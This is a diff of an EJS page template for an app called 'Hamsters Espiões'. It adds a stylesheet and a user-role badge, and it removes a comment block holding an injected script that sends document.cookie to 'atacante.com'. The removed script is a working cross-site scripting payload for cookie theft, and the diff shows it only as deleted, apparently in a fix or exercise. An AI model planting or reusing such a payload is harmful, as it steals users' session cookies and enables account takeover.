@@ -4,6 +4,7 @@
 <head>
     <meta charset="UTF-8">
     <title>Hamsters Espiões</title>
+    <link rel="stylesheet" href="/css/style.css">
 </head>
 
 <body>
@@ -11,6 +12,7 @@
         <p>Logado como <strong>
                 <%= usuarioEmail %>
             </strong> —
+            <span class="badge badge-<%= usuarioPapel %>"><%= usuarioPapel %></span>
         <form action="/logout" method="POST" style="display:inline;">
             <button type="submit">Sair</button>
         </form>
@@ -25,11 +27,6 @@
                 <p>Bem-vindo à Agência Internacional de Hamsters Espiões.</p>
                 <a href="/agentes">Ver agentes</a>
 
-                <div class="comentario">
-                    <script>
-                        fetch('https://atacante.com/roubo?c=' + document.cookie)
-                    </script>
-                </div>
 </body>
 
 </html>
